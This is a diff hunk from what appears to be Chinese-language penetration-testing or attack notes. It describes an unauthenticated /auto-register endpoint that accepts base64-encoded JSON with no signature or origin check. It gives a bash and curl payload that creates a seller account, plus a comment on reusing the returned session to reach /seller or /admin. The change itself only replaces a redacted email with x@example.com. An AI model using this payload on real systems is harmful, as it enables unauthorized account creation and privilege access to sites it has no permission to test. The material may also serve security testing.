@@ -35,7 +35,7 @@ done
 接受 base64(JSON)，**没有签名/时间戳/来源校验** → 直接建卖家号并自动登录（= 拿到后台低权身份）。
 
 ```bash
-J=$(printf '%s' '{"name":"x","email":"<EMAIL-REDACTED>","password":"Passw0rd!","phone":"+10000000000"}' | base64 -w0)
+J=$(printf '%s' '{"name":"x","email":"x@example.com","password":"Passw0rd!","phone":"+10000000000"}' | base64 -w0)
 curl -i -s -X POST 'https://target/auto-register' --data-urlencode "data=$J"
 # 观察是否直接下发 session/cookie；成功后用该会话进 /seller 或 /admin
 ```
